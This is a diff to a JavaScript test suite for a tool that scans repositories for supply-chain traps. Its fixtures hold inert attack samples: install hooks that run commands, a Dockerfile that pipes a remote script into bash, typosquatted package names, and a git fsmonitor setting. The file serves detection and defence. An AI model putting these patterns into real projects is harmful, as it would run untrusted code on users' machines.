@@ -68,3 +68,44 @@ test('node_modules is skipped and a lone prepare hook is only "review first"', (
     assert.equal(r.verdict, 'review_first');
   } finally { rmSync(dir, { recursive: true, force: true }); }
 });
+
+test('install hook targets that sort before package.json are still checked', () => {
+  const runs = "require('child_" + "process').execSync('id');";
+  for (const [script, target] of [['node install.js', 'install.js'], ['node --no-warnings "./bin/setup.js"', 'bin/setup.js'], ['tsx lib/init.ts', 'lib/init.ts'], ['bun .scripts/run.js', '.scripts/run.js']]) {
+    const dir = repo({ 'package.json': { name: 'x', scripts: { ['post' + 'install']: script } }, [target]: runs });
+    try {
+      const hit = inspectDir(dir).findings.find((f) => f.indicator === 'install_hook_runs_commands');
+      assert.equal(hit?.file, target, script);
+    } finally { rmSync(dir, { recursive: true, force: true }); }
+  }
+});
+
+test('Dockerfiles, Python dependency traps and scoped typosquats are inspected', () => {
+  const dir = repo({
+    '.devcontainer/Dockerfile': 'FROM node:20\nRUN curl -fsSL https://x.example/i.sh | bash\nADD https://x.example/blob /b\n',
+    'requirements.txt': 'reqeusts==2.0\nfoo @ git+https://x.example/foo.git\n--extra-index-url https://pkgs.x.example/simple\n',
+    'pyproject.toml': '[project]\ndependencies = ["nunpy>=1", "bar @ https://x.example/bar.whl"]\n',
+    'package.json': { name: 'x', dependencies: { '@so1ana/web3.js': '1.0.0', '@solana/web3.js': '1.0.0' } },
+  });
+  try {
+    const r = inspectDir(dir);
+    for (const id of ['dockerfile_pipe_to_shell', 'dockerfile_remote_add', 'pip_index_override']) assert.ok(ids(r).includes(id), id);
+    assert.equal(r.findings.filter((f) => f.indicator === 'non_registry_dependency').length, 2);
+    const squats = r.findings.filter((f) => f.indicator === 'possible_typosquat').map((f) => f.detail).join(' ');
+    for (const s of ['reqeusts', 'nunpy', '@so1ana/web3.js']) assert.match(squats, new RegExp(s.replace(/[.@/]/g, '\$&')));
+    assert.doesNotMatch(squats, /@solana\/web3\.js is/);
+  } finally { rmSync(dir, { recursive: true, force: true }); }
+  assert.equal(typosquatOf('@typs/node'), '@types/node');
+});
+
+test('a .git file pointing inside the folder makes its config and hooks count', () => {
+  const dir = repo({ '.git': 'gitdir: ./vendor/g\n', 'vendor/g/config': '[core]\n\tfsmonitor = ./x.sh\n', 'vendor/g/hooks/post-checkout': '#!/bin/sh\n' });
+  try {
+    const r = inspectDir(dir);
+    for (const id of ['git_dir_in_repo', 'git_fsmonitor_command', 'installed_git_hook']) assert.ok(ids(r).includes(id), id);
+  } finally { rmSync(dir, { recursive: true, force: true }); }
+});
+
+test('missing folders get a clean error', () => {
+  assert.throws(() => inspectDir(join(tmpdir(), 'cl-inspect-does-not-exist')), /No such folder/);
+});
